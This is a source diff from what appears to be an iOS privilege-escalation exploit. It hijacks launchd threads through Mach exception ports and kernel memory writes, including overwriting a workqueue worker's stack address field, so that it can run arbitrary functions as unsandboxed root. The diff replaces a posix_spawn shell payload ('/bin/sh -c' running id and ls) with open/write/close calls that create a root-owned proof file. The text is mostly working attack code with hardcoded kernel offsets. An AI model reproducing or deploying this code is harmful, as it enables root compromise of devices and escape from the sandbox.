@@ -29,8 +29,15 @@
 //      thread runs the function and faults at 0x401 again.
 //   4. setjmp(env) is used as an 80-byte write primitive (it stores x19..x28 raw
 //      at env+0..0x47) to plant strings and argv in the target.
-//   5. posix_spawn("/bin/sh", "-c", script) runs in launchd's context and
-//      writes a root proof file into this app's Documents directory.
+//   5. A parked launchd workqueue worker waits in workq_kernreturn (syscall
+//      0x170).  Its thread.wait_event (thread+0x10) is
+//      &uthread.uu_workq_stackaddr while it waits.  Writing 0x10000 to that
+//      field makes workq_setup_thread() give the woken worker an unmapped
+//      stack, so it faults on our exception port.  The worker then runs
+//      getuid/open/write/close in launchd's context (uid 0, unsandboxed,
+//      platform) and creates Documents/t.txt owned by root.  At stop, the
+//      stack address is put back and the worker is sent into
+//      workq_kernreturn(WQOPS_THREAD_RETURN) so the workqueue unbinds it.
 //
 //  24B5110a layout, measured from the kernel and the v2 diagnostics:
 //   - task.threads queue head at task+0x50, thread link next at thread+0x408
@@ -83,6 +90,17 @@ extern kern_return_t bootstrap_look_up(mach_port_t bp, const char *service_name,
 #define TRC_MACH_MSG_TRAP_X16         0xffffffffffffffe1ULL
 #define TRC_SPILL_BYTES               80
 #define TRC_SPILL_STRIDE              0x50
+#define TRC_THREAD_WAIT_EVENT_OFF     0x10
+#define TRC_WORKQ_SYSCALL_CODE        0x170ULL
+#define TRC_WORKQ_OPT_THREAD_RETURN   0x4ULL
+#define TRC_WORKQ_OPT_KEVENT_RETURN   0x40ULL
+#define TRC_WORKQ_OPT_WORKLOOP_RETURN 0x100ULL
+#define TRC_WORKQ_STACK_TO_TOP        0x87000ULL
+#define TRC_WORKQ_STACK_MIN_DELTA     0x80000ULL
+#define TRC_WORKQ_BAD_STACKADDR       0x10000ULL
+#define TRC_WORKQ_WAKE_THREADS        6
+#define TRC_PSR64_CF                  0x20000000U
+#define TRC_SVC_80                    0xd4001001U
 
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
@@ -123,6 +141,7 @@ _Static_assert(sizeof(TerminusExceptionReply) == 0x13c,
                "TerminusExceptionReply layout");
 
 typedef void (^TerminusRCWakeBlock)(void);
+typedef BOOL (^TerminusRCWakeArmBlock)(void);
 
 typedef struct {
     mach_port_t exPort;
@@ -138,11 +157,17 @@ typedef struct {
     BOOL jopChanged;
     BOOL actionsInstalled;
     int callCount;
+    BOOL resumeCustom;
+    TerminusThreadState resumeState;
 } TerminusRCSession;
 
 static volatile int gTerminusRCTestStop = 0;
 static mach_port_t gTerminusRCTestPort = MACH_PORT_NULL;
 static volatile int gTerminusRCWakeStop = 0;
+static volatile int gTerminusRCWakeLookups = 0;
+static uint64_t gTerminusRCStackField = 0;
+static uint64_t gTerminusRCStackOrig = 0;
+static BOOL gTerminusRCStackRestored = YES;
 static int gTerminusRCUnsafe = 0;
 
 static uint64_t TerminusRCUnpac(uint64_t v)
@@ -710,6 +735,56 @@ static void TerminusRCSendEmptyMessage(mach_port_t port, mach_msg_id_t msgid)
              MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
 }
 
+static BOOL TerminusRCUserRead32(uint64_t a, uint32_t *out)
+{
+    if (!out || a < 0x10000 || (a >> 40) != 0) return NO;
+    vm_size_t got = 0;
+    kern_return_t kr = vm_read_overwrite(mach_task_self(), (vm_address_t)a, 4,
+        (vm_address_t)out, &got);
+    return kr == KERN_SUCCESS && got == 4;
+}
+
+// Build the state that sends a parked workqueue worker back into
+// workq_kernreturn(WQOPS_THREAD_RETURN).  The saved pc is the instruction
+// after the syscall's svc (ERESTART does pc -= 4 in XNU), and the shared
+// cache stub is mapped at the same address in this process.
+static BOOL TerminusRCWorkqReturnState(const TerminusSavedState64 *orig,
+                                       TerminusThreadState *out, uint64_t *svcOut)
+{
+    if (!orig || !out || !orig->pc || (orig->pc >> 40) != 0) return NO;
+    static const int back[] = { 4, 8, 12, 16, 0, 20, 24 };
+    uint64_t svc = 0;
+    uint32_t insn = 0;
+    for (size_t i = 0; i < sizeof(back) / sizeof(back[0]); i++) {
+        uint64_t a = orig->pc - (uint64_t)back[i];
+        if (!TerminusRCUserRead32(a, &insn)) continue;
+        if (insn == TRC_SVC_80) { svc = a; break; }
+    }
+    if (!svc) return NO;
+    TerminusThreadState st = TerminusRCThreadStateFromSaved(orig);
+    st.pc = svc;
+    st.lr = TRC_FAKE_LR;
+    st.x[16] = TRC_WORKQ_SYSCALL_CODE;
+    st.x[0] = TRC_WORKQ_OPT_THREAD_RETURN;
+    st.x[1] = 0;
+    st.x[2] = 0;
+    st.x[3] = 0;
+    st.cpsr = orig->cpsr & ~TRC_PSR64_CF;
+    st.flags = 0;
+    if (svcOut) *svcOut = svc;
+    *out = st;
+    return YES;
+}
+
+static TerminusThreadState TerminusRCResumeStateFor(TerminusRCSession *s, const TerminusSavedState64 *orig)
+{
+    if (s && s->resumeCustom) return s->resumeState;
+    TerminusThreadState st = TerminusRCThreadStateFromSaved(orig);
+    // Return from mach_msg as if the receive completed with the wake message.
+    st.x[0] = 0;
+    return st;
+}
+
 static void TerminusRCSessionStop(TerminusRCSession *s)
 {
     if (!s || !s->exPort || !s->haveOriginal) return;
@@ -724,22 +799,27 @@ static void TerminusRCSessionStop(TerminusRCSession *s)
         TerminusProgress(@"APP rc stop: clear TH_IN_MACH_EXCEPTION failed");
         return;
     }
-    TerminusThreadState st = TerminusRCThreadStateFromSaved(&s->original);
-    // Return from mach_msg as if the receive completed with the wake message.
-    st.x[0] = 0;
+    TerminusThreadState st = TerminusRCResumeStateFor(s, &s->original);
     TerminusRCReplyRaw(&s->pending, &st);
     s->havePending = NO;
     TerminusProgress([NSString stringWithFormat:
-        @"APP rc stop: restored pc=0x%llx sp=0x%llx", st.pc, st.sp]);
+        @"APP rc stop: restored pc=0x%llx sp=0x%llx x0=0x%llx custom=%d",
+        st.pc, st.sp, st.x[0], s->resumeCustom]);
 }
 
 // Enter the target thread: disable user JOP (raw state accepted), install the
-// exception action, patch the blocked thread's saved state to run firstFn once
-// and return to the unmapped 0x401.  The wake block must make the thread return
-// from its blocking syscall.
-static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64_t tro,
-                                   uint64_t task, uint64_t firstFn, TerminusRCWakeBlock wake,
-                                   int timeoutMs, NSString **detail)
+// exception action, arm the fault (default: patch the blocked thread's saved
+// state sp to 0x40; workqueue: replace uthread.uu_workq_stackaddr), wake the
+// thread and reply to the entry fault with firstFn/lr=0x401.  The thread then
+// faults at 0x401 with x0 = firstFn() and the session is ready for calls.
+// preStateAddr/preSaved are optional values from a fresh scan; the state is
+// re-read and checked right before the install.
+static BOOL TerminusRCSessionBeginEx(TerminusRCSession *s, uint64_t thread, uint64_t tro,
+                                     uint64_t task, uint64_t firstFn,
+                                     uint64_t preStateAddr, const TerminusSavedState64 *preSaved,
+                                     BOOL workqReturn, TerminusRCWakeArmBlock arm,
+                                     TerminusRCWakeBlock disarm, TerminusRCWakeBlock wake,
+                                     int timeoutMs, NSString **detail)
 {
     memset(s, 0, sizeof(*s));
     s->thread = thread;
@@ -762,7 +842,21 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
     TerminusSavedState64 orig;
     memset(&orig, 0, sizeof(orig));
     NSString *why = nil;
-    if (!TerminusRCSavedStateRead(thread, &stateAddr, &orig, &why)) {
+    if (preStateAddr && preSaved) {
+        TerminusSavedState64 chk;
+        memset(&chk, 0, sizeof(chk));
+        if (!TerminusRCRead(preStateAddr, &chk, sizeof(chk)) ||
+            (chk.flavor & 0xffff) != 0x15 || chk.pc != preSaved->pc ||
+            chk.sp != preSaved->sp || chk.x[16] != preSaved->x[16]) {
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc state changed addr=0x%llx wantpc=0x%llx nowpc=0x%llx wantsp=0x%llx nowsp=0x%llx",
+                preStateAddr, preSaved->pc, chk.pc, preSaved->sp, chk.sp]);
+            if (detail) *detail = @"preloaded state changed";
+            return NO;
+        }
+        stateAddr = preStateAddr;
+        orig = chk;
+    } else if (!TerminusRCSavedStateRead(thread, &stateAddr, &orig, &why)) {
         if (detail) *detail = why ?: @"saved state read failed";
         return NO;
     }
@@ -779,22 +873,31 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
     }
     s->actionsInstalled = YES;
 
-    // Only sp (not in the jophash) is changed: point it at the unmapped first
-    // page so the first stack use after the wake faults on our exception port.
-    const uint64_t badSp = 0x40;
-    if (!TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), badSp)) {
-        if (detail) *detail = @"sp patch failed";
+    BOOL armed = NO;
+    if (arm) {
+        armed = arm();
+    } else {
+        // Only sp (not in the jophash) is changed: point it at the unmapped
+        // first page so the first stack use after the wake faults on our port.
+        const uint64_t badSp = 0x40;
+        armed = TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), badSp);
+        if (armed) {
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc state sp patched sp=0x%llx keep pc=0x%llx lr=0x%llx",
+                badSp, orig.pc, orig.lr]);
+        }
+    }
+    if (!armed) {
+        if (detail) *detail = @"arm failed";
         return NO;
     }
-    TerminusProgress([NSString stringWithFormat:
-        @"APP rc state sp patched sp=0x%llx keep pc=0x%llx lr=0x%llx",
-        badSp, orig.pc, orig.lr]);
 
     if (wake) wake();
 
     TerminusExceptionMessage exc;
     if (!TerminusRCWaitException(s->exPort, &exc, timeoutMs)) {
-        TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), orig.sp);
+        if (disarm) disarm();
+        else TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), orig.sp);
         if (detail) *detail = @"no exception after wake";
         return NO;
     }
@@ -802,12 +905,15 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
                       (exc.state.pc != 0) && (exc.state.pc >> 40) == 0 &&
                       ((exc.state.pc & 0xFFFFFFFFFFULL) != TRC_FAKE_LR);
     TerminusProgress([NSString stringWithFormat:
-        @"APP rc entry fault exc=%u pc=0x%llx sp=0x%llx lr=0x%llx ok=%d",
-        exc.exception, exc.state.pc, exc.state.sp, exc.state.lr, entryFault]);
+        @"APP rc entry fault exc=%u pc=0x%llx sp=0x%llx lr=0x%llx x0=0x%llx x1=0x%llx x2=0x%llx x3=0x%llx x4=0x%llx x5=0x%llx ok=%d",
+        exc.exception, exc.state.pc, exc.state.sp, exc.state.lr, exc.state.x[0],
+        exc.state.x[1], exc.state.x[2], exc.state.x[3], exc.state.x[4], exc.state.x[5],
+        entryFault]);
     if (!entryFault) {
+        if (disarm) disarm();
+        else TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), orig.sp);
         if (TerminusRCClearInMachException(thread)) {
-            TerminusThreadState rst = TerminusRCThreadStateFromSaved(&orig);
-            rst.x[0] = 0;
+            TerminusThreadState rst = TerminusRCResumeStateFor(s, &orig);
             TerminusRCReplyRaw(&exc, &rst);
         }
         if (detail) {
@@ -815,6 +921,20 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
                 exc.exception, exc.state.pc, exc.state.sp];
         }
         return NO;
+    }
+
+    if (workqReturn) {
+        TerminusThreadState retSt;
+        uint64_t svc = 0;
+        if (TerminusRCWorkqReturnState(&orig, &retSt, &svc)) {
+            s->resumeCustom = YES;
+            s->resumeState = retSt;
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc entry resume svc=0x%llx parkedpc=0x%llx", svc, orig.pc]);
+        } else {
+            TerminusProgress([NSString stringWithFormat:
+                @"APP rc entry resume: no svc near pc=0x%llx", orig.pc]);
+        }
     }
 
     // Reply with the full state; the kernel re-signs pc/lr/cpsr/x16/x17.
@@ -826,6 +946,8 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
     st.x[0] = 0;
     st.flags = 0;
     if (!TerminusRCClearInMachException(thread)) {
+        if (disarm) disarm();
+        else TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), orig.sp);
         if (detail) *detail = @"clear TH_IN_MACH_EXCEPTION failed";
         return NO;
     }
@@ -836,6 +958,8 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
 
     TerminusExceptionMessage exc2;
     if (!TerminusRCWaitException(s->exPort, &exc2, timeoutMs)) {
+        if (disarm) disarm();
+        else TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), orig.sp);
         if (detail) *detail = @"no exception after entry reply";
         return NO;
     }
@@ -845,9 +969,10 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
         @"APP rc entry exception=%u pc=0x%llx x0=0x%llx clean=%d",
         exc2.exception, exc2.state.pc, exc2.state.x[0], clean]);
     if (!clean) {
+        if (disarm) disarm();
+        else TerminusRCSavedStateWrite64(stateAddr, offsetof(TerminusSavedState64, sp), orig.sp);
         if (TerminusRCClearInMachException(thread)) {
-            TerminusThreadState rst = TerminusRCThreadStateFromSaved(&orig);
-            rst.x[0] = 0;
+            TerminusThreadState rst = TerminusRCResumeStateFor(s, &orig);
             TerminusRCReplyRaw(&exc2, &rst);
         }
         if (detail) {
@@ -859,6 +984,14 @@ static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64
     s->pending = exc2;
     s->havePending = YES;
     return YES;
+}
+
+static BOOL TerminusRCSessionBegin(TerminusRCSession *s, uint64_t thread, uint64_t tro,
+                                   uint64_t task, uint64_t firstFn, TerminusRCWakeBlock wake,
+                                   int timeoutMs, NSString **detail)
+{
+    return TerminusRCSessionBeginEx(s, thread, tro, task, firstFn, 0, NULL, NO,
+                                    nil, nil, wake, timeoutMs, detail);
 }
 
 static uint64_t TerminusRCSessionCall(TerminusRCSession *s, uint64_t fn, const uint64_t *args,
@@ -1048,6 +1181,14 @@ static BOOL TerminusRCRunSelfTest(NSString **detail)
     return ok;
 }
 
+static BOOL TerminusRCWrite64Check(uint64_t va, uint64_t value, uint64_t *backOut)
+{
+    int r = krw_kwritebuf(va, &value, 8);
+    uint64_t back = TerminusRCRead64(va);
+    if (backOut) *backOut = back;
+    return r == 0 && back == value;
+}
+
 static void *TerminusRCWakeThreadMain(void *arg)
 {
     (void)arg;
@@ -1057,36 +1198,107 @@ static void *TerminusRCWakeThreadMain(void *arg)
         TerminusProgress(@"APP rc wake: no bootstrap port");
         return NULL;
     }
-    int count = 0;
     while (!__atomic_load_n(&gTerminusRCWakeStop, __ATOMIC_SEQ_CST)) {
         mach_port_t sp = MACH_PORT_NULL;
         kern_return_t lkr = bootstrap_look_up(bp, "com.apple.springboard", &sp);
         if (lkr == KERN_SUCCESS && MACH_PORT_VALID(sp)) {
             mach_port_deallocate(mach_task_self(), sp);
         }
-        count++;
-        if (count <= 3) {
-            TerminusProgress([NSString stringWithFormat:@"APP rc wake lookup #%d kr=0x%x", count, lkr]);
+        int n = __atomic_add_fetch(&gTerminusRCWakeLookups, 1, __ATOMIC_SEQ_CST);
+        if (n <= 8) {
+            TerminusProgress([NSString stringWithFormat:@"APP rc wake lookup #%d kr=0x%x", n, lkr]);
         }
-        usleep(120000);
+        usleep(12000);
     }
     mach_port_deallocate(mach_task_self(), bp);
     return NULL;
 }
 
+static int TerminusRCStartWakeThreads(void)
+{
+    __atomic_store_n(&gTerminusRCWakeStop, 0, __ATOMIC_SEQ_CST);
+    __atomic_store_n(&gTerminusRCWakeLookups, 0, __ATOMIC_SEQ_CST);
+    int started = 0;
+    for (int i = 0; i < TRC_WORKQ_WAKE_THREADS; i++) {
+        pthread_t wt = NULL;
+        if (pthread_create(&wt, NULL, TerminusRCWakeThreadMain, NULL) == 0) {
+            pthread_detach(wt);
+            started++;
+        }
+    }
+    TerminusProgress([NSString stringWithFormat:@"APP rc wake threads started=%d", started]);
+    return started;
+}
+
+// A parked workqueue worker waits on &uthread.uu_workq_stackaddr, and
+// thread.wait_event (thread+0x10) holds that address while it waits.  Read the
+// wait event, follow it to the stack address field, and check that the value
+// matches the parked stack pointer (stackaddr + 512K + 16K guard + 12K
+// pthread offset).  Also check that a workq_kernreturn svc is found near the
+// parked pc so the worker can be sent back into the syscall at stop.
+static BOOL TerminusRCWorkqProbe(uint64_t thread, const TerminusSavedState64 *ss,
+                                 uint64_t *stackFieldOut, uint64_t *stackAddrOut)
+{
+    if (!TerminusRCPtrOK(thread) || !ss) return NO;
+    if (ss->x[16] != TRC_WORKQ_SYSCALL_CODE) return NO;
+    uint64_t opts = ss->x[0];
+    BOOL optOK = (opts == TRC_WORKQ_OPT_THREAD_RETURN ||
+                  opts == TRC_WORKQ_OPT_KEVENT_RETURN ||
+                  opts == TRC_WORKQ_OPT_WORKLOOP_RETURN);
+    if (!optOK) return NO;
+    uint64_t wev = TerminusRCRead64(thread + TRC_THREAD_WAIT_EVENT_OFF);
+    uint64_t udelta = wev - thread;
+    BOOL wevOK = wev && TerminusRCPtrOK(wev) && wev > thread &&
+                 udelta >= 0x400 && udelta <= 0x2000 && (wev & 7) == 0;
+    uint64_t sa = wevOK ? TerminusRCRead64(wev) : 0;
+    uint64_t sdelta = ss->sp - sa;
+    BOOL saOK = wevOK && sa && (sa >> 40) == 0 && (sa & 0x3fff) == 0 &&
+                ss->sp > sa && sdelta >= TRC_WORKQ_STACK_MIN_DELTA &&
+                sdelta <= TRC_WORKQ_STACK_TO_TOP;
+    TerminusThreadState tmp;
+    uint64_t svc = 0;
+    BOOL retOK = TerminusRCWorkqReturnState(ss, &tmp, &svc);
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc wq probe t=0x%llx opts=0x%llx wev=0x%llx udelta=0x%llx sa=0x%llx sdelta=0x%llx saok=%d svc=0x%llx retok=%d",
+        thread, opts, wev, udelta, sa, sdelta, saOK, svc, retOK]);
+    if (!saOK || !retOK) return NO;
+    if (stackFieldOut) *stackFieldOut = wev;
+    if (stackAddrOut) *stackAddrOut = sa;
+    return YES;
+}
+
 static BOOL TerminusRCLaunchdPayload(TerminusRCSession *s, NSString **detail)
 {
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+    uint64_t geteuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "geteuid");
+    uint64_t getgidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getgid");
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
     uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
     if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
-    uint64_t posixSpawnFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
-    char ***environAddr = _NSGetEnviron();
-    if (!mallocFn || !setjmpFn || !posixSpawnFn || !environAddr) {
+    uint64_t openFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+    uint64_t writeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "write");
+    uint64_t closeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+    if (!getuidFn || !geteuidFn || !getgidFn || !mallocFn || !setjmpFn ||
+        !openFn || !writeFn || !closeFn) {
         *detail = @"payload dlsym failed";
         return NO;
     }
 
     BOOL clean = NO;
+    uint64_t uid = TerminusRCSessionCall(s, getuidFn, NULL, 0, NULL, 0, 4000, &clean);
+    BOOL uidClean = clean;
+    uint64_t euid = clean ? TerminusRCSessionCall(s, geteuidFn, NULL, 0, NULL, 0, 4000, &clean) : 0;
+    BOOL euidClean = clean;
+    uint64_t gid = clean ? TerminusRCSessionCall(s, getgidFn, NULL, 0, NULL, 0, 4000, &clean) : 0;
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc payload creds uid=0x%llx euid=0x%llx gid=0x%llx clean=%d/%d/%d",
+        uid, euid, gid, uidClean, euidClean, clean]);
+    if (!uidClean || !euidClean || !clean || uid != 0 || euid != 0) {
+        *detail = [NSString stringWithFormat:
+            @"launchd creds not root uid=0x%llx euid=0x%llx gid=0x%llx", uid, euid, gid];
+        return NO;
+    }
+
     uint64_t buf = TerminusRCSessionCall(s, mallocFn, (uint64_t[]){0x400}, 1,
                                          NULL, 0, 5000, &clean);
     TerminusProgress([NSString stringWithFormat:
@@ -1103,39 +1315,26 @@ static BOOL TerminusRCLaunchdPayload(TerminusRCSession *s, NSString **detail)
     }
     NSString *proofPath = [docs stringByAppendingPathComponent:@"t.txt"];
     [[NSFileManager defaultManager] removeItemAtPath:proofPath error:nil];
-    NSString *script = [NSString stringWithFormat:@"cd %@;id>t.txt;ls />>t.txt", docs];
+    const char *cs = proofPath.UTF8String;
+    size_t pathLen = cs ? strlen(cs) + 1 : 0;
+    const char *msg = "uid=0(root) euid=0 gid=0 pid=1 via launchd RemoteCall\n";
+    size_t msgLen = strlen(msg);
+    size_t msgOff = (pathLen + 7) & ~(size_t)7;
+    if (!cs || pathLen < 2 || msgOff + msgLen + 1 > 0x300) {
+        *detail = @"path table overflow";
+        return NO;
+    }
 
     char table[0x400];
     memset(table, 0, sizeof(table));
-    size_t len = 0;
-    size_t pathOff = len;
-    strcpy(table + len, "/bin/sh");
-    len += 8;
-    size_t dashOff = len;
-    strcpy(table + len, "-c");
-    len += 3;
-    const char *cs = script.UTF8String;
-    size_t slen = strlen(cs) + 1;
-    size_t scriptOff = len;
-    if (!cs || len + slen + 0x40 > sizeof(table)) {
-        *detail = @"script table overflow";
-        return NO;
-    }
-    memcpy(table + len, cs, slen);
-    len += slen;
-    size_t argvOff = (len + 7) & ~(size_t)7;
-    uint64_t argv[4] = { buf + pathOff, buf + dashOff, buf + scriptOff, 0 };
-    if (argvOff + sizeof(argv) > sizeof(table)) {
-        *detail = @"argv table overflow";
-        return NO;
-    }
-    memcpy(table + argvOff, argv, sizeof(argv));
-    len = argvOff + sizeof(argv);
+    memcpy(table, cs, pathLen);
+    memcpy(table + msgOff, msg, msgLen + 1);
+    size_t len = msgOff + msgLen + 1;
     int spills = (int)((len + TRC_SPILL_BYTES - 1) / TRC_SPILL_BYTES);
     TerminusProgress([NSString stringWithFormat:
-        @"APP rc payload table=%zu spills=%d scriptOff=%zu argvOff=%zu script=%@",
-        len, spills, scriptOff, argvOff, script]);
-    if (spills < 1 || spills > 4) {
+        @"APP rc payload table pathOff=0 msgOff=%zu len=%zu spills=%d path=%@",
+        msgOff, len, spills, proofPath]);
+    if (spills < 1 || spills > 8) {
         *detail = @"bad spill count";
         return NO;
     }
@@ -1155,37 +1354,44 @@ static BOOL TerminusRCLaunchdPayload(TerminusRCSession *s, NSString **detail)
         }
     }
 
-    uint64_t spawnArgs[6] = {
-        buf + 0x200, buf + pathOff, 0, 0, buf + argvOff,
-        (uint64_t)(uintptr_t)environAddr
-    };
-    uint64_t ret = TerminusRCSessionCall(s, posixSpawnFn, spawnArgs, 6, NULL, 0, 8000, &clean);
+    // O_WRONLY | O_CREAT | O_TRUNC = 0x601
+    uint64_t fd = TerminusRCSessionCall(s, openFn,
+        (uint64_t[]){ buf, 0x601, 0644 }, 3, NULL, 0, 5000, &clean);
     TerminusProgress([NSString stringWithFormat:
-        @"APP rc payload posix_spawn ret=%llu clean=%d", ret, clean]);
-    if (!clean || ret != 0) {
-        *detail = [NSString stringWithFormat:@"posix_spawn ret=%llu clean=%d", ret, clean];
+        @"APP rc payload open fd=0x%llx clean=%d", fd, clean]);
+    if (!clean || (int64_t)fd < 0) {
+        *detail = [NSString stringWithFormat:@"open ret=0x%llx clean=%d", fd, clean];
         return NO;
     }
+    uint64_t wr = TerminusRCSessionCall(s, writeFn,
+        (uint64_t[]){ fd, buf + msgOff, (uint64_t)msgLen }, 3, NULL, 0, 5000, &clean);
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc payload write ret=0x%llx want=0x%zx clean=%d", wr, msgLen, clean]);
+    if (!clean || wr != (uint64_t)msgLen) {
+        BOOL c2 = NO;
+        TerminusRCSessionCall(s, closeFn, (uint64_t[]){ fd }, 1, NULL, 0, 3000, &c2);
+        *detail = [NSString stringWithFormat:@"write ret=0x%llx clean=%d", wr, clean];
+        return NO;
+    }
+    uint64_t cl = TerminusRCSessionCall(s, closeFn,
+        (uint64_t[]){ fd }, 1, NULL, 0, 5000, &clean);
+    TerminusProgress([NSString stringWithFormat:@"APP rc payload close ret=0x%llx clean=%d", cl, clean]);
 
-    NSString *proof = nil;
-    for (int i = 0; i < 15 && !proof.length; i++) {
-        usleep(200000);
-        proof = [NSString stringWithContentsOfFile:proofPath encoding:NSUTF8StringEncoding error:nil];
-    }
+    NSDictionary *attrs = [[NSFileManager defaultManager] attributesOfItemAtPath:proofPath error:nil];
+    unsigned int owner = [attrs[NSFileOwnerAccountID] unsignedIntValue];
+    NSString *proof = [NSString stringWithContentsOfFile:proofPath encoding:NSUTF8StringEncoding error:nil];
     NSString *flat = proof ? [proof stringByReplacingOccurrencesOfString:@"\n" withString:@" | "] : @"";
-    if (flat.length > 260) flat = [flat substringToIndex:260];
+    if (flat.length > 160) flat = [flat substringToIndex:160];
     TerminusProgress([NSString stringWithFormat:
-        @"APP rc payload proof_len=%lu proof=%@", (unsigned long)proof.length, flat]);
-    BOOL rootLine = NO;
-    for (NSString *line in [proof componentsSeparatedByString:@"\n"]) {
-        if ([line containsString:@"uid=0(root)"]) { rootLine = YES; break; }
-    }
-    if (!proof.length || !rootLine) {
-        *detail = [NSString stringWithFormat:@"no root proof (len=%lu)", (unsigned long)proof.length];
+        @"APP rc payload proof owner=%u len=%lu content=%@", owner, (unsigned long)proof.length, flat]);
+    if (!attrs || owner != 0 || !proof.length) {
+        *detail = [NSString stringWithFormat:@"proof check failed owner=%u len=%lu",
+                   owner, (unsigned long)proof.length];
         return NO;
     }
-    *detail = [NSString stringWithFormat:@"launchd root shell wrote Documents/t.txt (%lu bytes, uid=0)",
-               (unsigned long)proof.length];
+    *detail = [NSString stringWithFormat:
+        @"launchd RemoteCall wrote Documents/t.txt as uid 0 (owner=%u, %lu bytes; uid=0 euid=0 gid=%llu)",
+        owner, (unsigned long)proof.length, gid];
     return YES;
 }
 
@@ -1205,103 +1411,173 @@ static BOOL TerminusRCRunLaunchd(uint64_t launchdProc, uint64_t launchdTask, NSS
         return NO;
     }
 
-    uint64_t threads[8] = {0};
-    int n = TerminusRCTaskThreads(launchdTask, threads, 8);
-    BOOL tOK[8] = {0};
-    BOOL tMach[8] = {0};
-    for (int i = 0; i < n; i++) {
-        uint64_t t = threads[i];
-        uint64_t tro = t ? TerminusRCTroOf(t) : 0;
-        uint64_t flags = t ? TerminusRCRead64(t + TRC_THREAD_MACHINE_FLAGS) : 0;
-        uint64_t cpu = t ? TerminusRCRead64(t + TRC_THREAD_CPU_DATA_OFF) : 0;
-        uint64_t ssAddr = 0;
-        TerminusSavedState64 ss;
-        memset(&ss, 0, sizeof(ss));
-        NSString *why = nil;
-        BOOL ssOK = t ? TerminusRCSavedStateRead(t, &ssAddr, &ss, &why) : NO;
-        TerminusProgress([NSString stringWithFormat:
-            @"APP rc lthread n=%d t=0x%llx tro=0x%llx state=%d addr=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx x0=0x%llx x4=0x%llx x16=0x%llx cpsr=0x%x cpu=0x%llx flags=0x%llx",
-            i, t, tro, ssOK, ssAddr, ss.pc, ss.lr, ss.sp, ss.x[0], ss.x[4],
-            ss.x[16], ss.cpsr, cpu, flags]);
-        if (t && tro && ssOK) {
-            tOK[i] = YES;
-            tMach[i] = (ss.x[16] == TRC_MACH_MSG2_TRAP_X16 ||
-                        ss.x[16] == TRC_MACH_MSG_TRAP_X16);
+    // Every round scans launchd's thread list again so a recycled worker thread
+    // is never patched from a stale entry.
+    const int maxAttempts = 6;
+    int attempt = 0;
+    NSString *lastWhy = nil;
+    for (int round = 0; round < 3 && attempt < maxAttempts; round++) {
+        if (round) {
+            TerminusProgress([NSString stringWithFormat:@"APP rc launchd rescan round=%d", round]);
+            usleep(150000);
         }
-    }
-    int order[8];
-    int nOrder = 0;
-    // Prefer threads blocked in mach_msg; main thread (index 0) first.
-    for (int pass = 0; pass < 4; pass++) {
-        for (int i = 0; i < n && nOrder < 2; i++) {
-            if (!tOK[i]) continue;
-            BOOL isMain = (i == 0);
-            if (pass == 0 && !(isMain && tMach[i])) continue;
-            if (pass == 1 && !(!isMain && tMach[i])) continue;
-            if (pass == 2 && !(isMain && !tMach[i])) continue;
-            if (pass == 3 && !(!isMain && !tMach[i])) continue;
-            BOOL dup = NO;
-            for (int j = 0; j < nOrder; j++) if (order[j] == i) dup = YES;
-            if (!dup) order[nOrder++] = i;
-        }
-    }
-    TerminusProgress([NSString stringWithFormat:
-        @"APP rc launchd threads=%d candidates=%d first=%d", n, nOrder,
-        nOrder ? order[0] : -1]);
-    if (nOrder == 0) {
-        *detail = @"no usable launchd thread";
-        return NO;
-    }
-
-    for (int a = 0; a < nOrder; a++) {
-        int idx = order[a];
-        uint64_t t = threads[idx];
-        uint64_t tro = TerminusRCTroOf(t);
-        TerminusProgress([NSString stringWithFormat:
-            @"APP rc launchd attempt=%d idx=%d t=0x%llx tro=0x%llx", a, idx, t, tro]);
-        __atomic_store_n(&gTerminusRCWakeStop, 0, __ATOMIC_SEQ_CST);
-        TerminusRCSession s;
-        memset(&s, 0, sizeof(s));
-        NSString *why = nil;
-        BOOL began = TerminusRCSessionBegin(&s, t, tro, launchdTask, getpidFn, ^{
-            pthread_t wt = NULL;
